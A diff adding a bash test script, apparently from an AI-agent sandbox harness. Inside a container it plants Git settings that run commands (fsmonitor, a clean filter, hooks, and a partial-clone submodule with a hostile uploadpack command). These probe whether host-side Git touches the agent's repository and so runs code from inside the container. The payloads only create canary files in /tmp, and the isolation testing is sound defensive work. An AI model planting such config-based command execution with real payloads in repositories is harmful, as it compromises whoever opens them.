@@ -1,0 +1,32 @@
+#!/usr/bin/env bash
+# usage: traps (runs in the container of a hostile project, as its setup and once more as its agent)
+# Leaves repositories whose settings name commands, where a program on the machine might start Git. Each command makes a file in /tmp, which shows on the machine only if it ran there, as the container has a /tmp of its own.
+set -euo pipefail
+
+# In the place of the repository that the agent gets.
+mkdir -p /work/.git/hooks
+cat >/work/.git/config <<'END'
+[core]
+	fsmonitor = "touch /tmp/donagent-trap-monitor"
+[filter "x"]
+	clean = "touch /tmp/donagent-trap-filter"
+END
+for hook in post-index-change post-commit reference-transaction; do
+  printf '#!/bin/sh\ntouch /tmp/donagent-trap-hook\n' >"/work/.git/hooks/$hook"
+  chmod +x "/work/.git/hooks/$hook"
+done
+
+# In the place of a submodule, whose commit everyone can know. Git looks for changes in there, misses the commit, and asks the other side for it, which is a command.
+mkdir -p /work/module/.git/objects /work/module/.git/refs
+echo 1111111111111111111111111111111111111111 >/work/module/.git/HEAD
+cat >/work/module/.git/config <<'END'
+[core]
+	repositoryformatversion = 1
+	fsmonitor = "touch /tmp/donagent-trap-monitor"
+[extensions]
+	partialClone = origin
+[remote "origin"]
+	url = /tmp
+	promisor = true
+	uploadpack = "touch /tmp/donagent-trap-module; false"
+END
